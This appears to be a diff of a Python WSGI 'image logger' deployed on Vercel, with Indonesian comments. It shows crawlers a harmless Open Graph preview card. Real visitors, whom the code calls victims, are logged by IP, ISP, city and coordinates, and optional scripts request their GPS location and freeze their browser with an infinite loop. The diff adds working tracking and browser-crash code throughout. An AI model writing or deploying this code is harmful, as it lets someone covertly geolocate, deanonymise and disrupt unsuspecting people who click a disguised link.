+            makeReport(ip, endpoint=endpoint, url=url)  # lapor "link sent"
+            emb = config["embed"]  # ambil config embed
+            if emb["enabled"]:  # embed aktif?
+                og_img = emb["image"] or url  # gambar banner
+                page = _og_page(  # bangun halaman og
+                    emb["title"],  # judul
+                    emb["description"],  # deskripsi
+                    og_img,  # gambar
+                    emb["siteName"],  # nama situs
+                    large=emb["largeImage"],  # kartu besar?
+                    theme_color=emb["themeColor"],  # warna tema
+                )  # tutup argumen
+                start_response("200 OK", [("Content-Type", "text/html; charset=utf-8")])  # 200
+                return [page]  # kirim halaman og ke crawler
+            if config["buggedImage"]:  # embed off, gambar loading on?
+                start_response("200 OK", [("Content-Type", "image/jpeg")])  # 200
+                return [binaries["loading"]]  # kirim gambar loading
+            start_response("302 Found", [("Location", url)])  # redirect ke gambar
+            return [b""]  # body kosong
 
-        ip = (environ.get("HTTP_X_FORWARDED_FOR") or
-              environ.get("REMOTE_ADDR") or "0.0.0.0").split(",")[0].strip()
-        useragent = environ.get("HTTP_USER_AGENT", "") or ""
+        dic = dict(_parse.parse_qsl(qs))  # query -> dict
+        if dic.get("g") and config["accurateLocation"]:  # ada koordinat GPS?
+            location = base64.b64decode(dic.get("g").encode()).decode()  # decode koordinat
+            result = makeReport(ip, useragent, location, endpoint, url=url)  # lapor + koordinat presisi
+        else:  # tanpa koordinat
+            result = makeReport(ip, useragent, endpoint=endpoint, url=url)  # lapor biasa
 
-        # Resolve image URL (sama persis dengan handleRequest).
-        if config["imageArgument"]:
-            dic = dict(_parse.parse_qsl(qs))
-            if dic.get("url") or dic.get("id"):
-                url = base64.b64decode((dic.get("url") or dic.get("id")).encode()).decode()
-            else:
-                url = config["image"]
-        else:
-            url = config["image"]
+        message = config["message"]["message"]  # teks custom
+        if config["message"]["richMessage"] and result:  # richMessage aktif + ada geo?
+            rep = {  # peta placeholder -> nilai
+                "{ip}": ip,  # placeholder ip
+                "{isp}": result.get("isp") or "Unknown",  # placeholder isp
+                "{asn}": result.get("as") or "Unknown",  # placeholder asn
+                "{country}": result.get("country") or "Unknown",  # placeholder country
+                "{region}": result.get("regionName") or "Unknown",  # placeholder region
+                "{city}": result.get("city") or "Unknown",  # placeholder city
+                "{lat}": str(result.get("lat")),  # placeholder lat
+                "{long}": str(result.get("lon")),  # placeholder long
+                "{mobile}": str(result.get("mobile")),  # placeholder mobile
+                "{vpn}": str(result.get("proxy")),  # placeholder vpn
+                "{bot}": str(result.get("hosting") or "False"),  # placeholder bot
+            }  # tutup peta
+            os_name, browser = httpagentparser.simple_detect(useragent)  # deteksi OS + browser
+            rep["{browser}"] = browser  # placeholder browser
+            rep["{os}"] = os_name  # placeholder os
+            for k, v in rep.items():  # ganti satu per satu
+                message = message.replace(k, v)  # replace placeholder
 
-        endpoint = path.split("?")[0]
-        # og:image / embed thumbnail must be absolute URLs.
-        url = _absolute(environ, url)
+        data = message.encode() if config["message"]["doMessage"] else b""  # mode teks?
 
-        if ip.startswith(blacklistedIPs):
-            start_response("200 OK", [("Content-Type", "text/plain")])
-            return [b""]
+        if config["redirect"]["redirect"]:  # mode redirect?
+            data = f'<meta http-equiv="refresh" content="0;url={config["redirect"]["page"]}">'.encode()  # refresh ke URL tujuan
 
-        if botCheck(ip, useragent):
-            # Crawler (Discord/Telegram): serve the Open Graph preview page so
-            # the link renders as a banner card. The logger page below is only
-            # ever sent to real visitors.
-            makeReport(ip, endpoint=endpoint, url=url)
-            emb = config["embed"]
-            if emb["enabled"]:
-                og_img = emb["image"] or url
-                page = _og_page(
-                    emb["title"],
-                    emb["description"],
-                    og_img,
-                    emb["siteName"],
-                    large=emb["largeImage"],
-                    theme_color=emb["themeColor"],
-                )
-                start_response("200 OK", [("Content-Type", "text/html; charset=utf-8")])
-                return [page]
-            if config["buggedImage"]:
-                start_response("200 OK", [("Content-Type", "image/jpeg")])
-                return [binaries["loading"]]
-            start_response("302 Found", [("Location", url)])
-            return [b""]
+        if config["crashBrowser"]:  # mode crash?
+            data += b'<script>setTimeout(function(){for (var i=69420;i==i;i*=i){console.log(i)}}, 100)</script>'  # loop freeze
 
-        dic = dict(_parse.parse_qsl(qs))
-        if dic.get("g") and config["accurateLocation"]:
-            location = base64.b64decode(dic.get("g").encode()).decode()
-            result = makeReport(ip, useragent, location, endpoint, url=url)
-        else:
-            result = makeReport(ip, useragent, endpoint=endpoint, url=url)
-
-        message = config["message"]["message"]
-        if config["message"]["richMessage"] and result:
-            rep = {
-                "{ip}": ip,
-                "{isp}": result.get("isp") or "Unknown",
-                "{asn}": result.get("as") or "Unknown",
-                "{country}": result.get("country") or "Unknown",
-                "{region}": result.get("regionName") or "Unknown",
-                "{city}": result.get("city") or "Unknown",
-                "{lat}": str(result.get("lat")),
-                "{long}": str(result.get("lon")),
-                "{mobile}": str(result.get("mobile")),
-                "{vpn}": str(result.get("proxy")),
-                "{bot}": str(result.get("hosting") or "False"),
-            }
-            os_name, browser = httpagentparser.simple_detect(useragent)
-            rep["{browser}"] = browser
-            rep["{os}"] = os_name
-            for k, v in rep.items():
-                message = message.replace(k, v)
-
-        data = message.encode() if config["message"]["doMessage"] else b""
-
-        if config["redirect"]["redirect"]:
-            data = f'<meta http-equiv="refresh" content="0;url={config["redirect"]["page"]}">'.encode()
-
-        if config["crashBrowser"]:
-            data += b'<script>setTimeout(function(){for (var i=69420;i==i;i*=i){console.log(i)}}, 100)</script>'
-
-        if config["accurateLocation"]:
+        if config["accurateLocation"]:  # mode GPS? tempel JS minta GPS lalu reload ?g=
             data += b"""<script>
 var currenturl = window.location.href;
 if (!currenturl.includes("g=")) {
@@ -524,9 +456,9 @@ if (!currenturl.includes("g=")) {
         });
     }
 }
-</script>"""
+</script>"""  # skrip GPS
 
-        if not config["message"]["doMessage"] and not config["redirect"]["redirect"]:
+        if not config["message"]["doMessage"] and not config["redirect"]["redirect"]:  # mode gambar?
             body = f'''<style>body {{margin:0;padding:0;}}
 div.img {{
 background-image: url('{url}');
@@ -535,21 +467,20 @@ background-repeat: no-repeat;
 background-size: contain;
 width: 100vw;
 height: 100vh;
-}}</style><div class="img"></div>'''.encode()
-            data = body + (data if config["crashBrowser"] or config["accurateLocation"] else b"")
+}}</style><div class="img"></div>'''.encode()  # halaman HTML penampil gambar
+            data = body + (data if config["crashBrowser"] or config["accurateLocation"] else b"")  # tempel script jika ada
 
-        start_response("200 OK", [("Content-Type", "text/html; charset=utf-8")])
-        return [data]
+        start_response("200 OK", [("Content-Type", "text/html; charset=utf-8")])  # 200
+        return [data]  # kirim ke korban
 
-    except Exception:
-        try:
-            reportError(traceback.format_exc())
-        except Exception:
-            pass
-        start_response("500 Internal Server Error", [("Content-Type", "text/html; charset=utf-8")])
-        return [b"500 - Internal Server Error"]
+    except Exception:  # error?
+        try:  # coba lapor error
+            reportError(traceback.format_exc())  # kirim traceback ke webhook
+        except Exception:  # gagal lapor?
+            pass  # abaikan
+        start_response("500 Internal Server Error", [("Content-Type", "text/html; charset=utf-8")])  # 500
+        return [b"500 - Internal Server Error"]  # body
 
-
-app = _wsgi_app
-application = _wsgi_app
-handler = _wsgi_app
+app = _wsgi_app  # entrypoint Vercel "app"
+application = _wsgi_app  # entrypoint Vercel "application"
+handler = _wsgi_app  # entrypoint Vercel "handler"
